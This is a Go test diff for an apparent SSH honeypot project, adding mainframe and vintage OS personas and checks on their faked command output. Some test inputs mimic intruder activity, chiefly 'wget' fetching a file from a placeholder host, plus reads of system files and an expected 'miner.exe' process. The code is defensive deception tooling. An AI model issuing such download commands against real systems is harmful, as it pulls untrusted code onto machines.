@@ -28,19 +28,23 @@ import (
 	"github.com/tstromberg/confuSSHion/pkg/env/haiku"
 	"github.com/tstromberg/confuSSHion/pkg/env/hisilicon"
 	"github.com/tstromberg/confuSSHion/pkg/env/inferno"
+	"github.com/tstromberg/confuSSHion/pkg/env/multics"
 	"github.com/tstromberg/confuSSHion/pkg/env/netbsdvax"
 	"github.com/tstromberg/confuSSHion/pkg/env/openbsdarm64"
 	"github.com/tstromberg/confuSSHion/pkg/env/openeuler"
 	"github.com/tstromberg/confuSSHion/pkg/env/opensuse"
 	"github.com/tstromberg/confuSSHion/pkg/env/openvms"
 	"github.com/tstromberg/confuSSHion/pkg/env/openwrt"
+	"github.com/tstromberg/confuSSHion/pkg/env/os400"
 	"github.com/tstromberg/confuSSHion/pkg/env/plan9"
 	"github.com/tstromberg/confuSSHion/pkg/env/raspios"
 	"github.com/tstromberg/confuSSHion/pkg/env/redstar"
 	"github.com/tstromberg/confuSSHion/pkg/env/solaris11"
 	"github.com/tstromberg/confuSSHion/pkg/env/ubuntuamd64"
 	"github.com/tstromberg/confuSSHion/pkg/env/ultrix"
+	"github.com/tstromberg/confuSSHion/pkg/env/unicos"
 	"github.com/tstromberg/confuSSHion/pkg/env/windows11"
+	"github.com/tstromberg/confuSSHion/pkg/env/zos"
 	"github.com/tstromberg/confuSSHion/pkg/holodeck"
 	"github.com/tstromberg/confuSSHion/pkg/personality"
 	"github.com/tstromberg/confuSSHion/pkg/store"
@@ -798,6 +802,50 @@ func TestSSHExecNewPersonasEndToEnd(t *testing.T) {
 				{cmd: "tasklist", wantOut: "miner.exe"},
 			},
 		},
+		{
+			name:       "unicos",
+			persona:    mustPersonaE(unicos.New(nil, unicos.Config{})),
+			user:       "dkowalsk",
+			wantBanner: unicos.DefaultSSHBanner,
+			checks: []sshExecCheck{
+				{cmd: "uname -a", wantOut: "sn9417 sn9417 10.0.0.5 roo.2 CRAY J90"},
+				{cmd: "qstat -a", wantOut: "mrivera"},
+				{cmd: "wget http://192.0.2.10/x", wantErr: "wget: Command not found.", wantRC: 1}, // csh
+			},
+		},
+		{
+			name:       "zos",
+			persona:    mustPersonaE(zos.New(nil, zos.Config{})),
+			user:       "kmorgan",
+			wantBanner: zos.DefaultSSHBanner,
+			checks: []sshExecCheck{
+				{cmd: "uname -a", wantOut: "OS/390 SYSA 29.00 04 3931"},
+				{cmd: `cat "//'SYS1.PARMLIB(IEASYS00)'"`, wantOut: "OMVS=00,"},
+				{cmd: "wget http://192.0.2.10/x", wantErr: "sh: wget: FSUM7351 not found", wantRC: 127},
+			},
+		},
+		{
+			name:       "os400",
+			persona:    mustPersonaE(os400.New(nil, os400.Config{})),
+			user:       "dmueller",
+			wantBanner: os400.DefaultSSHBanner,
+			checks: []sshExecCheck{
+				{cmd: "uname -a", wantOut: "OS400 glisprd 5 7 00F8C3D2481B"},
+				{cmd: `system "DSPLIBL"`, wantOut: "QSYS"},
+				{cmd: "cat /proc/cpuinfo", wantErr: "/proc/cpuinfo", wantRC: 2},
+			},
+		},
+		{
+			name:       "multics",
+			persona:    mustPersonaE(multics.New(nil, multics.Config{})),
+			user:       "Hollis",
+			wantBanner: multics.DefaultSSHBanner,
+			checks: []sshExecCheck{
+				{cmd: "who", wantOut: "Hollis.SysAdmin"},
+				{cmd: "print_wdir", wantOut: ">user_dir_dir>SysAdmin>Hollis"},
+				{cmd: "uname -a", wantErr: "Segment uname not found.", wantRC: 1},
+			},
+		},
 	}
 
 	origHostKey := *hostKeyFlag
@@ -809,6 +857,14 @@ func TestSSHExecNewPersonasEndToEnd(t *testing.T) {
 			verifySSHExecPersona(t, p.name, p.persona, p.user, p.wantBanner, p.checks)
 		})
 	}
+}
+
+// mustPersonaE returns p, failing the test binary on a constructor error.
+func mustPersonaE(p env.Persona, err error) env.Persona {
+	if err != nil {
+		panic(err)
+	}
+	return p
 }
 
 func verifySSHExecPersona(t *testing.T, name string, persona env.Persona, user, wantBanner string, checks []sshExecCheck) {
@@ -1118,6 +1174,9 @@ func TestSSHExecAntiHoneypotProbeAllPOSIXPersonas(t *testing.T) {
 		{name: "haiku", user: "user", persona: mustPersona(haiku.New(nil, haiku.Config{}))},
 		{name: "aix", user: "root", persona: mustPersona(aix73.New(nil, aix73.Config{}))},
 		{name: "ultrix", user: "root", persona: mustPersona(ultrix.New(nil, ultrix.Config{}))},
+		{name: "unicos", user: "dkowalsk", persona: mustPersona(unicos.New(nil, unicos.Config{}))},
+		{name: "zos", user: "kmorgan", persona: mustPersona(zos.New(nil, zos.Config{}))},
+		{name: "os400", user: "dmueller", persona: mustPersona(os400.New(nil, os400.Config{}))},
 		// jkrueger's login shell is bash; the other ArcaOS accounts get CMD.EXE.
 		{name: "arcaos", user: "jkrueger", persona: mustPersona(arcaos.New(nil, arcaos.Config{}))},
 	}
